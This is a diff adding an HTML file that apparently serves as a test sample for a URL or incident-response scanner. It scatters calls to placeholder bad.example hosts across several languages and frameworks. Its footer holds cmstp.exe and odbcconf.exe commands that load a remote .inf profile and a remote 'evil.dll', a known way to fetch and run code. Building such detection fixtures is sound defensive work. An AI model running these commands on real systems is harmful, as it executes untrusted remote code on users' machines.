@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#168)</title></head>
+<body>
+<footer>
+  <pre>
+  cmstp.exe /ni /s "https://m168-native-cmstp.bad.example/profile.inf"
+  odbcconf.exe /a {REGSVR "https://m168-native-odbcconf.bad.example/evil.dll"}
+  </pre>
+  // .NET WebView2 / CefSharp / Process leftovers
+  webView.NavigateToString('<html>https://m168-dotnet-navigate-to-string.bad.example/x</html>');
+  ChromiumWebBrowser browser; browser.Load("https://m168-dotnet-cefsharp-load.bad.example/page");
+  Process.Start("https://m168-dotnet-process-start.bad.example/open");
+  // Android Coil / Swift Kingfisher
+  imageLoader.load("https://m168-android-coil.bad.example/c.png")
+  imageView.kf.setImage(with: URL(string: "https://m168-swift-kingfisher.bad.example/k.png")) // kingfisher leftover
+  <script>
+  superagent.get(`https://m168-js-superagent-tpl.bad.example/z`);
+  </script>
+</footer>
+</body>
+</html>
